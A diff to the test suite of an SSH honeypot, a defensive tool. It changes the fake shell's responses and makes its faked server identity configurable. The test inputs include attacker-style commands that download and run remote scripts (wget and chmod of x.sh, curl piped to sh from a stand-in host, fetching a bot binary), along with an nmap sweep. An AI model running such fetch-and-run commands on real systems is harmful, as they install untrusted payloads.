@@ -130,7 +130,7 @@ def test_honeypot_fake_shell_answers():
     assert ssh_honeypot.answer("whoami; id") == "root\nuid=0(root) gid=0(root) groups=0(root)"
     out = ssh_honeypot.answer("cd /tmp && wget http://198.51.100.7/x.sh; chmod +x x.sh; ./x.sh")
     assert "Connection timed out" in out and "198.51.100.7" in out
-    assert ssh_honeypot.answer("nmap -sS 10.0.0.0/8") == "-bash: nmap: command not found"
+    assert ssh_honeypot.answer("nmap -sS 10.0.0.0/8") == "Command 'nmap' not found, but can be installed with:\napt install nmap"
     assert ssh_honeypot.answer("exit") is None
     assert ssh_honeypot.URL_RE.findall("curl -s https://evil.example/a.sh|sh") == ["https://evil.example/a.sh"]
 
@@ -154,9 +154,10 @@ def test_ssh_honeypot_records_credentials_and_commands(monkeypatch):
             # weak password: lands in the fake shell
             async with asyncssh.connect("127.0.0.1", 28022, username="root", password="123456", known_hosts=None,
                                         client_keys=None, preferred_auth="password") as conn:
-                assert conn.get_extra_info("server_version").startswith("SSH-2.0-OpenSSH_8.9p1 Ubuntu")
+                me = ssh_honeypot.identity()
+                assert conn.get_extra_info("server_version") == "SSH-2.0-" + me.ssh_version
                 r = await conn.run("uname -a; wget http://198.51.100.7/bot.arm7", check=False)
-                assert "Linux srv-web01" in r.stdout and "Connection timed out" in r.stdout
+                assert f"Linux {me.hostname} {me.kernel_release}" in r.stdout and "Connection timed out" in r.stdout
             await asyncio.sleep(0.3)
         finally:
             await ssh_honeypot.reconfigure(0)
